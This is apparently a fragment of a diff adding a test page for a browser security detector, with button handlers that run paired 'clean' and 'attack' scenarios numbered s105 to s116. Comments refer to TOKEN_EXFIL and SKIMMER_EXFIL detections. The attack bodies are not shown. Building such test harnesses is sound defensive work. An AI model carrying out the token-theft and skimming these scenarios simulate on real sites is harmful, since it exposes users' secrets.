+    document.getElementById('btn-s106-atk').addEventListener('click', runS106Atk);
+    document.getElementById('btn-s107-clean').addEventListener('click', runS107Clean);
+    document.getElementById('btn-s107-atk').addEventListener('click', runS107Atk);
+    document.getElementById('btn-s108-clean').addEventListener('click', runS108Clean);
+    document.getElementById('btn-s108-atk').addEventListener('click', runS108Atk);
+    document.getElementById('btn-s109-clean').addEventListener('click', runS109Clean);
+    document.getElementById('btn-s109-atk').addEventListener('click', runS109Atk);
+    document.getElementById('btn-s110-clean').addEventListener('click', runS110Clean);
+    document.getElementById('btn-s110-atk').addEventListener('click', runS110Atk);
+    document.getElementById('btn-s111-clean').addEventListener('click', runS111Clean);
+    document.getElementById('btn-s111-atk').addEventListener('click', runS111Atk);
+    document.getElementById('btn-s112-clean').addEventListener('click', runS112Clean);
+    document.getElementById('btn-s112-atk').addEventListener('click', runS112Atk);
+    document.getElementById('btn-s113-clean').addEventListener('click', runS113Clean);
+    document.getElementById('btn-s113-atk').addEventListener('click', runS113Atk);
+    document.getElementById('btn-s114-clean').addEventListener('click', runS114Clean);
+    document.getElementById('btn-s114-atk').addEventListener('click', runS114Atk);
+    document.getElementById('btn-s115-clean').addEventListener('click', runS115Clean);
+    document.getElementById('btn-s115-atk').addEventListener('click', runS115Atk);
+    document.getElementById('btn-s116-clean').addEventListener('click', runS116Clean);
+    document.getElementById('btn-s116-atk').addEventListener('click', runS116Atk);
+
+    document.getElementById('btn-run-all-wave10').addEventListener('click', async () => {
+      // Run s108Clean (cookieStore.getAll + same-site fetch) LAST in Phase 1 so subsequent Phase 1 cross-site fetches don't consume the per-host TOKEN_EXFIL dedup slot!
+      const cleanFns = [
+        runS105Clean,
+        runS106Clean,
+        runS107Clean,
+        runS109Clean,
+        runS110Clean,
+        runS111Clean,
+        runS112Clean,
+        runS113Clean,
+        runS114Clean,
+        runS115Clean,
+        runS116Clean,
+        runS108Clean
+      ];
+      for (const fn of cleanFns) {
+        await fn();
+        await wait(20);
+      }
+
+      // Run s108Atk (TOKEN_EXFIL) FIRST before any secret-read SKIMMER_EXFIL activates the 2.5s secret window!
+      const atkFns = [
+        runS108Atk,
+        runS112Atk,
+        runS115Atk,
+        runS105Atk,
+        runS106Atk,
+        runS107Atk,
+        runS109Atk,
+        runS110Atk,
+        runS111Atk,
+        runS113Atk,
+        runS114Atk,
+        runS116Atk
+      ];
+      for (const fn of atkFns) {
+        await fn();
+        await wait(90);
+      }
+    });
+  </script>
+</body>
+</html>
